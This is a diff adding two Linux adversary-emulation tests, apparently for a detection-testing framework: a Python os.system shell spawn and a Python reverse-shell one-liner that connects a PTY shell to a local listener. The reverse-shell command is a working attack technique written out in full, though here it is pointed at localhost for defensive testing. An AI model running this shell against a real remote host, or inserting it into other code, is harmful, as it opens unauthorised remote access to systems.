@@ -171,3 +171,42 @@ atomic_tests:
         $which_python -c "import pty;pty.spawn('/bin/bash')"
         exit
       name: sh
+  - name: Python os.system shell spawn
+    description: |
+      Spawns a shell from an inline Python command with os.system.
+
+      Upon successful execution: The output of `id`, run by a shell that Python started, is printed.
+
+      References:
+      - https://docs.python.org/3/library/os.html#os.system
+    supported_platforms:
+    - linux
+    executor:
+      command: |
+        python3 -c 'import os; os.system("/bin/sh -c id")'
+      name: sh
+      elevation_required: false
+  - name: Python reverse shell with pty.spawn
+    description: |
+      Python one-liner reverse shell that redirects stdio to a socket and spawns a PTY shell. A local listener on 127.0.0.1 sends 'id' and 'exit'.
+
+      Upon successful execution: The local listener prints the output of `id` that it received from the reverse shell.
+
+      References:
+      - https://swisskyrepo.github.io/InternalAllTheThings/cheatsheets/shell-reverse-cheatsheet/
+      - https://docs.python.org/3/library/pty.html
+    supported_platforms:
+    - linux
+    input_arguments:
+      port:
+        description: Local port for the reverse shell listener
+        type: integer
+        default: 4445
+    executor:
+      command: |
+        python3 -c 'import socket,time;s=socket.socket();s.setsockopt(socket.SOL_SOCKET,socket.SO_REUSEADDR,1);s.bind(("127.0.0.1",#{port}));s.listen(1);s.settimeout(20);c,_=s.accept();time.sleep(1);c.sendall(b"id\nexit\n");time.sleep(2);print(c.recv(65536).decode(errors="replace"))' &
+        sleep 1
+        timeout 15 python3 -c 'import socket,os,pty;s=socket.socket();s.connect(("127.0.0.1",#{port}));[os.dup2(s.fileno(),f) for f in (0,1,2)];pty.spawn("/bin/sh")'
+        wait
+      name: sh
+      elevation_required: false
